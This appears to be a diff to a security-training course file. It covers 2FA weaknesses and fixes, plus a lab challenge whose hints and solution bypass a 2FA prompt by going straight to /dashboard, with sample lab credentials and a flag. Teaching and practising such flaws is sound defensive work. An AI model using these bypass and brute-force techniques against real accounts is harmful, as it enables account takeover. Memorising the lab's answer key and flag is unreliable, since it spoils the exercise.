+| **No rate limit on the code** | Brute-force a 6-digit TOTP (1,000,000 options): minutes if unthrottled |
 | **Code reuse / no expiry** | Replay a code seen once; or the same code works for a long window |
 | **Backup codes weak** | Sequential or short backup codes, no lockout |
 | **Flawed "remember this device"** | A forgeable or guessable trusted-device cookie skips 2FA forever |
@@ -1075,31 +1075,31 @@ The attacker, who has the password but not the phone, logs in at step 1 and then
 
 ## Rate limiting is a security control, not just ops
 
-The 6-digit code is only strong because you get a few tries. Lockout and backoff must apply to the **2FA endpoint**, the **login endpoint**, and **password reset** — per account and per IP. Watch for the subtle gaps: throttling by IP only (rotate IPs), throttling login but not the code check, or a counter that resets when a new code is sent (request a new code every N tries).
+The 6-digit code is only strong because you get a few tries. Lockout and backoff must apply to the **2FA endpoint**, the **login endpoint**, and **password reset**, per account and per IP. Watch for the subtle gaps: throttling by IP only (rotate IPs), throttling login but not the code check, or a counter that resets when a new code is sent (request a new code every N tries).
 
 ## The fixes
 
 - **Enforce the factor on the thing that matters.** Keep the session in a \`pending_mfa\` state after step 1; grant no access until the code verifies. Have \`requireLogin\` (or a gate on every sensitive route) assert \`session.mfaPassed === true\`. Better: make step 1 issue only a short-lived token that \`/verify\` exchanges for the real session.
 - **Verify server-side**, never from a client field.
-- **Rate-limit and lock out** the code check; expire codes in ~30–60s and make them single-use.
+- **Rate-limit and lock out** the code check; expire codes in ~30-60s and make them single-use.
 - **Protect every door**: reset, recovery, "remember me", and API tokens must not be a way around MFA.
 `,
       challenge: {
         type: 'browser',
         title: 'Lab: walk past the 2FA prompt',
-        brief: `A password dump gave you working credentials for the **Sentinel** admin console: \`j.okafor@sentinel.lab\` / \`autumn2023\`. The console demands a 6-digit authenticator code after the password — and you don't have Jola's phone.
+        brief: `A password dump gave you working credentials for the **Sentinel** admin console: \`j.okafor@sentinel.lab\` / \`autumn2023\`. The console demands a 6-digit authenticator code after the password, and you don't have Jola's phone.
 
 Sign in with the password and reach the dashboard anyway. The flag is on it.`,
         flag: 'FLAG{a_2fa_page_is_not_2fa}',
         hints: [
-          'Sign in with the password. You land on the 2FA page — and notice your session cookie is already set. Submitting a wrong code just fails; you don\'t need to submit one at all.',
+          'Sign in with the password. You land on the 2FA page and notice your session cookie is already set. Submitting a wrong code just fails; you don\'t need to submit one at all.',
           'The 2FA page is just a page. Where would it have sent you *after* a correct code? Try going there directly.',
           'Navigate straight to `/dashboard` (address bar or Request builder) instead of entering a code.',
         ],
         solution: `
-1. Sign in as \`j.okafor@sentinel.lab\` / \`autumn2023\`. You're shown the "enter your 6-digit code" page — but the session cookie is already set, and entering a wrong code just errors.
+1. Sign in as \`j.okafor@sentinel.lab\` / \`autumn2023\`. You're shown the "enter your 6-digit code" page, but the session cookie is already set, and entering a wrong code just errors.
 2. The server authenticated you at step 1 and only *displays* the 2FA page; the dashboard checks that a session exists, not that 2FA passed. Go straight to \`/dashboard\`.
-3. The console loads, note says "Second factor NOT verified — yet here you are", and the flag is \`FLAG{a_2fa_page_is_not_2fa}\`.
+3. The console loads, note says "Second factor NOT verified, yet here you are", and the flag is \`FLAG{a_2fa_page_is_not_2fa}\`.
 
 **Fix:** keep the session \`pending_mfa\` until the code verifies, and gate \`/dashboard\` (and every sensitive route) on \`mfaPassed === true\`.`,
         scenario: {
